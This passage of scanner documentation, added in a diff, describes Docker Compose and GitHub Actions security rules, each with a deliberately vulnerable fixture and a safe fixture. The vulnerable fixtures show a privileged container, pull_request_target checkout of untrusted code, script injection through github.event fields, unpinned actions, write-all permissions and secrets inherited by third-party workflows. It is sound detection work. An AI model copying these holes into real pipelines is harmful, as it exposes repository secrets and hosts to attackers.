+**Safe example** ([`src/lib/rules/fixtures/dockerfile-curl-pipe-sh.safe.Dockerfile`](../src/lib/rules/fixtures/dockerfile-curl-pipe-sh.safe.Dockerfile)):
+
+```dockerfile
+FROM ubuntu:22.04
+RUN apt-get update && apt-get install -y curl
+RUN curl -fsSL -o /tmp/install.sh https://example.com/install.sh \
+    && sha256sum -c /tmp/install.sha256 \
+    && sh /tmp/install.sh
+USER appuser
+CMD ["app"]
+```
+
+### IAC_COMPOSE_PRIVILEGED_CONTAINER
+
+**Docker Compose privileged container enabled**
+
+Container runs with privileged mode enabled ('privileged: true'), disabling container isolation and granting root privileges to all host devices.
+
+- **CWE:** `CWE-250`
+- **Severity:** `HIGH`
+- **Languages:** Docker Compose
+- **Disable:** `disabledRules: ["IAC_COMPOSE_PRIVILEGED_CONTAINER"]` (family flag: `iacRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/compose-privileged.vulnerable.yaml`](../src/lib/rules/fixtures/compose-privileged.vulnerable.yaml)):
+
+```yaml
+services:
+  web:
+    image: nginx:1.25.3
+    privileged: true
+```
+
+**Safe example** ([`src/lib/rules/fixtures/compose-privileged.safe.yaml`](../src/lib/rules/fixtures/compose-privileged.safe.yaml)):
+
+```yaml
+services:
+  web:
+    image: nginx:1.25.3
+    privileged: false
+    cap_add:
+      - NET_BIND_SERVICE
+```
+
+## GitHub Actions Workflows
+
+### WORKFLOW_PULL_REQUEST_TARGET_CHECKOUT
+
+**PR target trigger with PR head checkout**
+
+pull_request_target runs with base repository permissions and secrets; checking out the untrusted PR head allows arbitrary code execution with secret access.
+
+- **CWE:** `CWE-94`
+- **Severity:** `CRITICAL`
+- **Languages:** GitHub Actions YAML
+- **Disable:** `disabledRules: ["WORKFLOW_PULL_REQUEST_TARGET_CHECKOUT"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/rule1-pr-target-checkout.vulnerable.yml`](../src/lib/rules/fixtures/rule1-pr-target-checkout.vulnerable.yml)):
+
+```yaml
+name: Vulnerable PR Target Workflow
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+permissions:
+  contents: read
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout PR head
+        uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: npm test
+```
+
+**Safe example** ([`src/lib/rules/fixtures/rule1-pr-target-checkout.safe.yml`](../src/lib/rules/fixtures/rule1-pr-target-checkout.safe.yml)):
+
+```yaml
+name: Safe PR Target Workflow
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+permissions:
+  contents: read
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout base branch (safe)
+        uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+      - run: npm test
+```
+
+### WORKFLOW_SCRIPT_INJECTION
+
+**Script injection via github.event context**
+
+Direct expansion of untrusted <code v-pre>$&#123;&#123; github.event.* &#125;&#125;</code> inside run: allows attacker-controlled payload to escape string bounds and execute arbitrary commands.
+
+- **CWE:** `CWE-94`
+- **Severity:** `HIGH`
+- **Languages:** GitHub Actions YAML
+- **Disable:** `disabledRules: ["WORKFLOW_SCRIPT_INJECTION"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/rule2-script-injection.vulnerable.yml`](../src/lib/rules/fixtures/rule2-script-injection.vulnerable.yml)):
+
+```yaml
+name: Vulnerable Script Injection
+on:
+  issues:
+    types: [opened]
+
+permissions:
+  issues: read
+
+jobs:
+  print-title:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Print issue title
+        run: echo "Issue title is ${{ github.event.issue.title }}"
+```
+
+**Safe example** ([`src/lib/rules/fixtures/rule2-script-injection.safe.yml`](../src/lib/rules/fixtures/rule2-script-injection.safe.yml)):
+
+```yaml
+name: Safe Script Injection Prevention
+on:
+  issues:
+    types: [opened]
+
+permissions:
+  issues: read
+
+jobs:
+  print-title:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Print issue title safely
+        env:
+          ISSUE_TITLE: ${{ github.event.issue.title }}
+        run: echo "Issue title is $ISSUE_TITLE"
+```
+
+### WORKFLOW_UNPINNED_ACTION
+
+**Action not pinned to full commit SHA**
+
+Using mutable tags or branches for third-party actions exposes workflows to supply-chain attacks if the tag is modified or compromised.
+
+- **CWE:** `CWE-829`
+- **Severity:** `MEDIUM`
+- **Languages:** GitHub Actions YAML
+- **Disable:** `disabledRules: ["WORKFLOW_UNPINNED_ACTION"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/rule3-unpinned-action.vulnerable.yml`](../src/lib/rules/fixtures/rule3-unpinned-action.vulnerable.yml)):
+
+```yaml
+name: Vulnerable Unpinned Action
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout with mutable tag
+        uses: actions/checkout@v4
+      - name: Setup Node with branch ref
+        uses: actions/setup-node@main
+```
+
+**Safe example** ([`src/lib/rules/fixtures/rule3-unpinned-action.safe.yml`](../src/lib/rules/fixtures/rule3-unpinned-action.safe.yml)):
+
+```yaml
+name: Safe Pinned Action
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout with full SHA
+        uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
+      - name: Local action (safe)
+        uses: ./.github/actions/custom-linter
+```
+
+### WORKFLOW_PERMISSIONS_BROAD_OR_MISSING
+
+**Excessive or missing workflow permissions**
+
+Workflow specifies broad permissions: write-all or omits top-level permissions, inheriting default repository write access.
+
+- **CWE:** `CWE-250`
+- **Severity:** `HIGH`
+- **Languages:** GitHub Actions YAML
+- **Disable:** `disabledRules: ["WORKFLOW_PERMISSIONS_BROAD_OR_MISSING"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/rule4-permissions-write-all.vulnerable.yml`](../src/lib/rules/fixtures/rule4-permissions-write-all.vulnerable.yml)):
+
+```yaml
+name: Vulnerable Permissions Write-All
+on:
+  push:
+    branches: [main]
+
+permissions: write-all
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+      - run: npm test
+```
+
+**Safe example** ([`src/lib/rules/fixtures/rule4-permissions.safe.yml`](../src/lib/rules/fixtures/rule4-permissions.safe.yml)):
+
+```yaml
+name: Safe Explicit Permissions
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+  pull-requests: read
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+      - run: npm test
+```
+
+### WORKFLOW_SECRETS_INHERIT_THIRD_PARTY
+
+**Secrets inherit on third-party reusable workflow**
+
+Passing 'secrets: inherit' to an external reusable workflow transmits all repository secrets to external third-party code.
+
+- **CWE:** `CWE-200`
+- **Severity:** `HIGH`
+- **Languages:** GitHub Actions YAML
+- **Disable:** `disabledRules: ["WORKFLOW_SECRETS_INHERIT_THIRD_PARTY"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/rule5-secrets-inherit.vulnerable.yml`](../src/lib/rules/fixtures/rule5-secrets-inherit.vulnerable.yml)):
+
+```yaml
+name: Vulnerable Secrets Inherit
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  call-external:
+    uses: third-party-org/shared-workflows/.github/workflows/deploy.yml@b4ffde65f46336ab88eb53be808477a3936bae11
+    secrets: inherit
+```
+
+**Safe example** ([`src/lib/rules/fixtures/rule5-secrets-inherit.safe.yml`](../src/lib/rules/fixtures/rule5-secrets-inherit.safe.yml)):
+
+```yaml
+name: Safe Secrets Inherit
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  call-local:
+    uses: ./.github/workflows/local-reusable.yml
+    secrets: inherit
+
+  call-external-explicit:
+    uses: third-party-org/shared-workflows/.github/workflows/deploy.yml@b4ffde65f46336ab88eb53be808477a3936bae11
+    secrets:
+      deploy_key: ${{ secrets.DEPLOY_KEY }}
+```
